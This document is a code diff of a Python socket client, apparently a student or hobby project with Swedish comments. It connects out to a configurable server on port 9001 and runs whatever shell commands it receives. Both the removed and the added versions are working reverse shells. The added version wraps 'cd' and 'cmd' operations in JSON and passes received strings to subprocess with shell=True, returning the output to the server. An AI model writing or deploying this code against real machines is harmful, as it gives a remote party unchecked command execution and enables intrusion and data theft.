@@ -1,54 +1,91 @@
-from pathlib import Path
-import hashlib
-import os
 import socket
-import subprocess 
+import json
+import os
+import subprocess
 
-host = "" #IP address
-port = 9001 #Vilken nätverksport som ska användas för att ansluta till servern
-s = socket.socket(socket.AF_INET, socket.SOCK_STREAM)
+HOST = ""
+PORT = 9001
 
-def socket_creation():
-    try:
-        s = socket.socket(socket.AF_INET, socket.SOCK_STREAM)
-        print("Socket created successfully.")
-        return s
-    except socket.error as e:
-        print(f"Socket creation failed: {e}")
-        return None
-    
+
+def handle_request(request):
+    if not isinstance(request, dict):
+        return {
+            "status": "error",
+            "result": "Invalid request"
+        }
+
+    operation = request.get("operation")
+    arguments = request.get("arguments", [])
+
+    match operation:
+        
+        case "cd":
+            if isinstance(arguments, list) and len(arguments) == 1:
+                try:
+                    current_dir = os.getcwd()
+                    os.chdir(arguments[0])
+                    
+                    return {
+                        "status": "success",
+                        "result": f"Changed directory from {current_dir} to {os.getcwd()}"
+                    }
+                except Exception as e:
+                    return {
+                        "status": "error",
+                        "result": str(e)
+                    }
+        case "cmd":
+            if isinstance(arguments, list) and len(arguments) == 1:
+                try:
+                    result = subprocess.run(
+                        arguments[0], shell=True, capture_output=True, text=True
+                    )
+                    return {
+                        "status": "success",
+                        "result": result.stdout if result.returncode == 0 else result.stderr
+                    }
+                except Exception as e:
+                    return {
+                        "status": "error",
+                        "result": str(e)
+                    }  
+    return {
+        "status": "error",
+        "result": "Unknown operation or invalid arguments"
+    }
 
 def connect():
     try:
-        s.connect((host, port))
-        print(f"Connected to {host}:{port}")
-        while True:
-            command = s.recv(4096).decode()
-            if command.lower() == "exit":
-                break
-            output = subprocess.getoutput(command)
-            s.sendall(output.encode())
-        return s
-    except socket.error as e:
+        with socket.socket(socket.AF_INET, socket.SOCK_STREAM) as s:
+            s.connect((HOST, PORT))
+            print(f"Connected to {HOST}:{PORT}")
+
+            with s.makefile("rb") as reader:
+                for line in reader:
+                    try:
+                        request = json.loads(line.decode())
+                        print(f"Received request: {request}")
+                        response = handle_request(request)
+                        print(f"Sending response: {response}")
+
+                    except (ValueError, UnicodeError) as e:
+                        response = {
+                            "status": "error",
+                            "result": str(e)
+                        }
+
+                    s.sendall(
+                        (json.dumps(response) + "\n").encode()
+                    )
+
+            print("Server disconnected.")
+
+    except KeyboardInterrupt:
+        print("\nClient stopped.")
+
+    except OSError as e:
         print(f"Connection failed: {e}")
-        return None
 
-def select_file():
-    path = Path(input("Enter file path: ").strip('"'))
 
-    if not path.is_file():
-        print("File does not exist.")
-        return None
-
-    with path.open("rb") as f:
-        data = f.read()
-
-    print(f"Filename: {path.name}")
-    print(f"Size: {len(data)} bytes")
-    print(f"SHA-256: {hashlib.sha256(data).hexdigest()}")
-
-    return path
-
-socket_creation()
-connect()
-#selected_file = select_file()
+if __name__ == "__main__":
+    connect()
